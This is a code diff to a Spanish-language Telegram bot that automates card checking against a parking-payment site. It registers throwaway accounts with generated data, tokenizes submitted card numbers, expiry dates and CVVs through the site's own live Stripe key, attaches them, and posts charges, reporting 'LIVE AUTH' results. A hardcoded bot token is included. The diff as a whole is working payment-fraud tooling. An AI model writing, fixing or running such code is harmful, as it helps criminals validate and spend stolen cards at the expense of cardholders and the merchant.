@@ -17,6 +17,10 @@ BOT_TOKEN = os.getenv(
     "BOT_TOKEN", "8683769348:AAHfqc_ZRJj_tfALTGt3uMBDoiZeuoYK-OY"
 ).strip()
 DOMAIN = "https://park.inde.com.mx"
+STRIPE_PK = os.getenv(
+    "STRIPE_PK",
+    "pk_live_51RHyHUG8QJFMX2nwSlgBFRkQqgq3L4nESnN8TnPkhZFxdfo1zCPkzTCk7JYQE9qEW2xkBnaq3e7CaHNTOsHL9QhB00RTlU6Kpr",
+).strip()
 INERTIA_VERSION = os.getenv(
     "INERTIA_VERSION", "10635f61390c60da2f5d7fbf3a987f84"
 )
@@ -79,8 +83,8 @@ class ParkINDEMassBot:
         s.headers.update(
             {
                 "User-Agent": (
-                    "Mozilla/5.0 (Linux; Android 10) AppleWebKit/537.36 "
-                    "(KHTML, like Gecko) Chrome/124.0.0.0 Mobile Safari/537.36"
+                    "Mozilla/5.0 (Android 14; Mobile; rv:164.0) "
+                    "Gecko/164.0 Firefox/164.0"
                 )
             }
         )
@@ -152,14 +156,22 @@ class ParkINDEMassBot:
                 return inp["value"]
         return ""
 
+    def _refrescar_csrf(self, sesion, url):
+        resp = sesion.get(url, timeout=15)
+        xsrf = self._get_xsrf_token(sesion)
+        if xsrf:
+            return xsrf, resp
+        return self._extract_csrf_fallback(resp.content), resp
+
     def _build_laravel_headers(
         self,
         sesion,
+        token_override=None,
         referer=f"{DOMAIN}/balance",
         inertia=False,
         accept_json=False,
     ):
-        xsrf = self._get_xsrf_token(sesion)
+        xsrf = token_override or self._get_xsrf_token(sesion)
         headers = {
             "Accept": (
                 "application/json, text/plain, */*"
@@ -191,20 +203,67 @@ class ParkINDEMassBot:
             return match_msg.group(1).strip()
         return limpio[:150]
 
-    def _registrar_cuenta_gen(self, sesion):
-        resp_reg_page = sesion.get(f"{DOMAIN}/register", timeout=15)
-        csrf_form = self._extract_csrf_fallback(resp_reg_page.content)
-        xsrf_reg = self._get_xsrf_token(sesion)
+    def _crear_stripe_payment_method(self, carta, mes, ano, cvv, holder_name):
+        num_limpio = re.sub(r"\D", "", str(carta or ""))
+        mes_limpio = str(mes or "").strip().lstrip("0") or "1"
+        ano_str = str(ano or "").strip()
+        if len(ano_str) == 2:
+            ano_limpio = "20" + ano_str
+        else:
+            ano_limpio = ano_str
+        cvc_limpio = str(cvv or "").strip()
 
+        form_data = {
+            "type": "card",
+            "card[number]": num_limpio,
+            "card[exp_month]": mes_limpio,
+            "card[exp_year]": ano_limpio,
+            "card[cvc]": cvc_limpio,
+            "billing_details[name]": holder_name,
+            "key": STRIPE_PK,
+        }
+        headers_stripe = {
+            "Origin": DOMAIN,
+            "Referer": f"{DOMAIN}/",
+            "User-Agent": (
+                "Mozilla/5.0 (Android 14; Mobile; rv:164.0) "
+                "Gecko/164.0 Firefox/164.0"
+            ),
+        }
+
+        resp = requests.post(
+            "https://api.stripe.com/v1/payment_methods",
+            data=form_data,
+            headers=headers_stripe,
+            timeout=20,
+        )
+        try:
+            data_json = resp.json()
+        except Exception:
+            data_json = {}
+
+        if resp.status_code == 200 and isinstance(data_json, dict) and data_json.get("id"):
+            return True, data_json["id"], "Stripe PM creado."
+
+        err_msg = "Error al crear Stripe PaymentMethod."
+        if isinstance(data_json, dict) and isinstance(data_json.get("error"), dict):
+            err_msg = (
+                data_json["error"].get("message")
+                or data_json["error"].get("code")
+                or err_msg
+            )
+        return False, None, f"{err_msg} (HTTP {resp.status_code})"
+
+    def _registrar_cuenta_gen(self, sesion):
+        csrf_reg, _ = self._refrescar_csrf(sesion, f"{DOMAIN}/register")
         reg_headers = self._build_laravel_headers(
             sesion,
+            token_override=csrf_reg,
             referer=f"{DOMAIN}/register",
             inertia=True,
             accept_json=False,
         )
         reg_headers["Content-Type"] = "application/json"
-        if xsrf_reg and "X-XSRF-TOKEN" not in reg_headers:
-            reg_headers["X-XSRF-TOKEN"] = xsrf_reg
 
         datos_gen = self._gen_random_data()
         payload_reg = {
@@ -214,8 +273,8 @@ class ParkINDEMassBot:
             "password_confirmation": datos_gen["password_confirmation"],
             "terms": datos_gen["terms"],
         }
-        if csrf_form:
-            payload_reg["_token"] = csrf_form
+        if csrf_reg:
+            payload_reg["_token"] = csrf_reg
 
         r_reg = sesion.post(
             f"{DOMAIN}/register",
@@ -236,42 +295,19 @@ class ParkINDEMassBot:
             or "Auth\\/Register" in r_reg.text
             or '"component":"Auth/Register"' in r_reg.text
         ):
-            return False, self._limpiar_mensaje_respuesta(r_reg.text)
-        return True, ""
+            return False, self._limpiar_mensaje_respuesta(r_reg.text), datos_gen["name"]
+        return True, "", datos_gen["name"]
 
-    def _obtener_pm_y_wallet(self, sesion, referer=f"{DOMAIN}/balance"):
-        payment_method_id = None
+    def _obtener_wallet_id(self, sesion, referer=f"{DOMAIN}/balance"):
         wallet_id = None
-
-        r_pm = sesion.get(
-            f"{DOMAIN}/payment-methods",
-            headers=self._build_laravel_headers(
-                sesion, referer=referer, accept_json=True
-            ),
-            timeout=15,
-        )
-        logger.info(
-            "GET /payment-methods -> status=%s body=%s",
-            r_pm.status_code,
-            r_pm.text[:140].replace("\n", " "),
-        )
-        if r_pm.status_code == 200:
-            try:
-                pm_json = r_pm.json()
-                pm_list = (
-                    pm_json.get("data", [])
-                    if isinstance(pm_json, dict)
-                    else []
-                )
-                if pm_list:
-                    payment_method_id = pm_list[0].get("id")
-            except Exception:
-                pass
-
+        csrf_token, _ = self._refrescar_csrf(sesion, referer)
         r_wallet = sesion.get(
             f"{DOMAIN}/api/wallet",
             headers=self._build_laravel_headers(
-                sesion, referer=referer, accept_json=True
+                sesion,
+                token_override=csrf_token,
+                referer=referer,
+                accept_json=True,
             ),
             timeout=15,
         )
@@ -291,25 +327,22 @@ class ParkINDEMassBot:
                     )
             except Exception:
                 pass
+        return wallet_id
 
-        return payment_method_id, wallet_id
-
-    def _asociar_tarjeta(self, sesion, carta, mes, ano, cvv):
-        sesion.get(f"{DOMAIN}/payment-method/create", timeout=15)
-        payment_method_id, wallet_id = self._obtener_pm_y_wallet(
-            sesion, referer=f"{DOMAIN}/payment-method/create"
+    def _asociar_tarjeta_stripe(self, sesion, carta, mes, ano, cvv, holder_name):
+        csrf_create, _ = self._refrescar_csrf(
+            sesion, f"{DOMAIN}/payment-method/create"
         )
-        if not payment_method_id:
-            return (
-                False,
-                None,
-                wallet_id,
-                "Falta método de pago asociado (payment_method_id obligatorio "
-                "en cuenta nueva sin Stripe PM).",
-            )
+        ok_pm, payment_method_id, msg_pm = self._crear_stripe_payment_method(
+            carta, mes, ano, cvv, holder_name
+        )
+        if not ok_pm or not payment_method_id:
+            return False, None, msg_pm
 
+        csrf_assoc = self._get_xsrf_token(sesion) or csrf_create
         headers_pm = self._build_laravel_headers(
             sesion,
+            token_override=csrf_assoc,
             referer=f"{DOMAIN}/payment-method/create",
             inertia=True,
             accept_json=False,
@@ -318,10 +351,6 @@ class ParkINDEMassBot:
         payload_pm = {
             "payment_method_id": payment_method_id,
             "default_payment_method": False,
-            "number": re.sub(r"\D", "", str(carta)),
-            "exp_month": int(str(mes).strip()),
-            "exp_year": str(ano).strip(),
-            "cvc": str(cvv).strip(),
         }
         r_assoc = sesion.post(
             f"{DOMAIN}/payment-method",
@@ -338,15 +367,9 @@ class ParkINDEMassBot:
             return (
                 False,
                 payment_method_id,
-                wallet_id,
                 self._limpiar_mensaje_respuesta(r_assoc.text),
             )
-        return (
-            True,
-            payment_method_id,
-            wallet_id,
-            f"Asociada ({payment_method_id}).",
-        )
+        return True, payment_method_id, f"Asociada ({payment_method_id})."
 
     def charge_card_via_web_flow(
         self, carta, mes, ano, cvv, importe=50, modo="charge"
@@ -376,7 +399,7 @@ class ParkINDEMassBot:
         rep_msg = ""
 
         try:
-            registrado, err_reg = self._registrar_cuenta_gen(sesion)
+            registrado, err_reg, holder_name = self._registrar_cuenta_gen(sesion)
             if not registrado:
                 reset_sesion = True
                 status = "failed"
@@ -387,8 +410,10 @@ class ParkINDEMassBot:
                     else "Falló el registro automático de cuenta."
                 )
             else:
-                asociada, payment_method_id, wallet_id, msg_asoc = (
-                    self._asociar_tarjeta(sesion, carta, mes, ano, cvv)
+                asociada, payment_method_id, msg_asoc = (
+                    self._asociar_tarjeta_stripe(
+                        sesion, carta, mes, ano, cvv, holder_name
+                    )
                 )
 
                 if not asociada:
@@ -400,17 +425,13 @@ class ParkINDEMassBot:
                     tipo_resultado = "LIVE AUTH"
                     rep_msg = f"LIVE AUTH / FONDOS · {msg_asoc}"
                 else:
-                    resp_balance_page = sesion.get(
-                        f"{DOMAIN}/balance", timeout=15
+                    csrf_balance, _ = self._refrescar_csrf(
+                        sesion, f"{DOMAIN}/balance"
                     )
-                    xsrf_token = self._get_xsrf_token(
-                        sesion
-                    ) or self._extract_csrf_fallback(resp_balance_page.content)
-
-                    if not wallet_id:
-                        _, wallet_id = self._obtener_pm_y_wallet(
-                            sesion, referer=f"{DOMAIN}/balance"
-                        )
+                    wallet_id = self._obtener_wallet_id(
+                        sesion, referer=f"{DOMAIN}/balance"
+                    )
+                    csrf_final = self._get_xsrf_token(sesion) or csrf_balance
 
                     payload_cargo = {
                         "amount": monto_objetivo,
@@ -420,11 +441,12 @@ class ParkINDEMassBot:
                         payload_cargo["wallet_id"] = wallet_id
 
                     headers_cargo = self._build_laravel_headers(
-                        sesion, referer=f"{DOMAIN}/balance", inertia=True
+                        sesion,
+                        token_override=csrf_final,
+                        referer=f"{DOMAIN}/balance",
+                        inertia=True,
                     )
                     headers_cargo["Content-Type"] = "application/json"
-                    if xsrf_token and "X-XSRF-TOKEN" not in headers_cargo:
-                        headers_cargo["X-XSRF-TOKEN"] = xsrf_token
 
                     r_resul = sesion.post(
                         f"{DOMAIN}/balance",
@@ -585,6 +607,15 @@ def registrar_handlers(app_telebot):
         markup.add(btn_auth, btn_20, btn_50, btn_100, btn_200)
         app_telebot.reply_to(
             message, "Selecciona una opción:", reply_markup=markup
+        )
+
+    @app_telebot.message_handler(commands=["reset"])
+    def resetearEstado(message):
+        user_selected_action.pop(message.chat.id, None)
+        gestor = obtener_gestor()
+        gestor._init_pool()
+        app_telebot.send_message(
+            message.chat.id, "Estado y pool de sesiones reiniciados."
         )
 
     @app_telebot.message_handler(
